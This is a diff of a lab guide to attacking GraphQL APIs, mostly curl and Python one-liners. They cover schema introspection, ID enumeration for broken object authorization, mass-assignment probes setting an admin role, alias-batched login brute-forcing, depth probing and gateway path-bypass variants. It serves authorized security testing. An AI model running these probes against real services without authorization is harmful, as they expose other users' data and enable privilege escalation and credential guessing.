@@ -7,7 +7,7 @@ Authorized-lab recipes for mapping a GraphQL schema, testing a stateless JWT ver
 Ask the server to describe itself before forming a hypothesis:
 
 ```bash
-curl -sS http://target.local/graphql -H 'Content-Type: application/json' -d '{"query":"{__schema{types{name,fields{name}}}}"}' | jq '.data.__schema.types'
+curl -sS http://[REDACTED-HOST]/graphql -H 'Content-Type: application/json' -d '{"query":"{__schema{types{name,fields{name}}}}"}' | jq '.data.__schema.types'
 ```
 
 `data.__schema` means introspection is open. A validation error naming `__schema` means it is closed; keep the wording, it fingerprints the engine and often still leaks field suggestions.
@@ -17,7 +17,7 @@ curl -sS http://target.local/graphql -H 'Content-Type: application/json' -d '{"q
 Request names, arguments, input objects, and return types together; save the response once and query the file instead of re-sending:
 
 ```bash
-curl -sS http://target.local/graphql -H 'Content-Type: application/json' -d '{"query":"{__schema{types{name fields{name args{name type{kind name ofType{name}}} type{kind name ofType{name}}} inputFields{name type{kind name ofType{name}}}}}}"}' > schema.json
+curl -sS http://[REDACTED-HOST]/graphql -H 'Content-Type: application/json' -d '{"query":"{__schema{types{name fields{name args{name type{kind name ofType{name}}} type{kind name ofType{name}}} inputFields{name type{kind name ofType{name}}}}}}"}' > schema.json
 jq -r '.data.__schema.types[] | select(.fields) | .name as $t | .fields[] | $t + "." + .name + "(" + (.args | map(.name) | join(",")) + ")"' schema.json
 jq -r '.data.__schema.types[] | select(.inputFields) | .name as $t | .inputFields[] | $t + "." + .name + ": " + (.type.name // .type.ofType.name)' schema.json
 ```
@@ -39,13 +39,13 @@ printf 'Paste:%d' 1 | base64 -w0
 Send the global ID through `node` with the token you already hold:
 
 ```bash
-curl -sS http://target.local/graphql -H 'Content-Type: application/json' -H "Authorization: Bearer $TOKEN" -d '{"query":"query($id:ID!){node(id:$id){id ... on Paste{title body owner{id}}}}","variables":{"id":"UGFzdGU6MQ=="}}'
+curl -sS http://[REDACTED-HOST]/graphql -H 'Content-Type: application/json' -H "Authorization: Bearer $TOKEN" -d '{"query":"query($id:ID!){node(id:$id){id ... on Paste{title body owner{id}}}}","variables":{"id":"UGFzdGU6MQ=="}}'
 ```
 
 Enumerate neighbor IDs and compare the owner field across responses:
 
 ```bash
-for i in $(seq 1 30); do python3 -c 'import base64,json,sys; print(json.dumps({"query":"query($id:ID!){node(id:$id){id ... on Paste{title body}}}","variables":{"id":base64.b64encode(("Paste:%d" % int(sys.argv[1])).encode()).decode()}}))' "$i" | curl -sS http://target.local/graphql -H 'Content-Type: application/json' -H "Authorization: Bearer $TOKEN" --data-binary @-; echo; done
+for i in $(seq 1 30); do python3 -c 'import base64,json,sys; print(json.dumps({"query":"query($id:ID!){node(id:$id){id ... on Paste{title body}}}","variables":{"id":base64.b64encode(("Paste:%d" % int(sys.argv[1])).encode()).decode()}}))' "$i" | curl -sS http://[REDACTED-HOST]/graphql -H 'Content-Type: application/json' -H "Authorization: Bearer $TOKEN" --data-binary @-; echo; done
 ```
 
 A resolver that trusts `node(id:)` but never compares the object owner with the token subject is the finding. Test every object through each path (`node`, `paste`, nested `owner.pastes`); authorization is often enforced in only one.
@@ -55,7 +55,7 @@ A resolver that trusts `node(id:)` but never compares the object owner with the 
 Send fields the input type does not advertise, especially ones visible on the output type:
 
 ```bash
-curl -sS http://target.local/graphql -H 'Content-Type: application/json' -H "Authorization: Bearer $TOKEN" -d '{"query":"mutation($input:ProfileInput!){updateProfile(input:$input){id role}}","variables":{"input":{"displayName":"x","role":"admin","isAdmin":true,"ownerId":1}}}'
+curl -sS http://[REDACTED-HOST]/graphql -H 'Content-Type: application/json' -H "Authorization: Bearer $TOKEN" -d '{"query":"mutation($input:ProfileInput!){updateProfile(input:$input){id role}}","variables":{"input":{"displayName":"x","role":"admin","isAdmin":true,"ownerId":1}}}'
 ```
 
 Compare the advertised input type with the fields the resolver applies; a schema that silently accepts extra keys is the mass-assignment signal.
@@ -63,7 +63,7 @@ Compare the advertised input type with the fields the resolver applies; a schema
 Aliases duplicate one operation inside a single request, defeating per-request rate limits and making credential or ID enumeration cheap:
 
 ```bash
-curl -sS http://target.local/graphql -H 'Content-Type: application/json' -d '{"query":"mutation($u:String!,$p1:String!,$p2:String!,$p3:String!){a:login(username:$u,password:$p1){accessToken} b:login(username:$u,password:$p2){accessToken} c:login(username:$u,password:$p3){accessToken}}","variables":{"u":"guest","p1":"a","p2":"b","p3":"c"}}'
+curl -sS http://[REDACTED-HOST]/graphql -H 'Content-Type: application/json' -d '{"query":"mutation($u:String!,$p1:String!,$p2:String!,$p3:String!){a:login(username:$u,password:$p1){accessToken} b:login(username:$u,password:$p2){accessToken} c:login(username:$u,password:$p3){accessToken}}","variables":{"u":"guest","p1":"a","p2":"b","p3":"c"}}'
 ```
 
 Most engines still score each alias for depth and complexity; keep the amplification modest and watch for a rejection that names the limit.
@@ -73,13 +73,13 @@ Most engines still score each alias for depth and complexity; keep the amplifica
 Probe the recursion budget on a cyclic type path (`pastes.owner.pastes...`), adding one level per request:
 
 ```bash
-python3 -c 'import json; d=8; print(json.dumps({"query":"{pastes{"*d+"id"+"}"*d}))' | curl -sS http://target.local/graphql -H 'Content-Type: application/json' --data-binary @-
+python3 -c 'import json; d=8; print(json.dumps({"query":"{pastes{"*d+"id"+"}"*d}))' | curl -sS http://[REDACTED-HOST]/graphql -H 'Content-Type: application/json' --data-binary @-
 ```
 
 When introspection is disabled, recover names from validation errors. Send one candidate per request at shallow depth so the error names the exact field; a `Did you mean` list is a free dictionary:
 
 ```bash
-for f in user users me admin flag; do python3 -c 'import json,sys; print(json.dumps({"query":"{ " + sys.argv[1] + " { id } }"}))' "$f" | curl -sS http://target.local/graphql -H 'Content-Type: application/json' --data-binary @-; echo; done
+for f in user users me admin flag; do python3 -c 'import json,sys; print(json.dumps({"query":"{ " + sys.argv[1] + " { id } }"}))' "$f" | curl -sS http://[REDACTED-HOST]/graphql -H 'Content-Type: application/json' --data-binary @-; echo; done
 ```
 
 Type errors also reveal argument shapes (`Int!`, `String!`, `ID!`); feed each discovered field back into the census until suggestions stop adding names.
@@ -91,7 +91,7 @@ An API gateway is a second verifier holding a different view of the same request
 ```bash
 # One path, seven spellings: the gateway matcher and the upstream router can normalize differently
 for p in /admin /admin/ /ADMIN //admin /.%2e/admin '/admin;.js' '/admin/..;/x'; do
-  printf '%-18s %s\n' "$p" "$(curl -s -o /dev/null -w '%{http_code}' "http://target.local$p")"
+  printf '%-18s %s\n' "$p" "$(curl -s -o /dev/null -w '%{http_code}' "http://[REDACTED-HOST]$p")"
 done
 ```
 
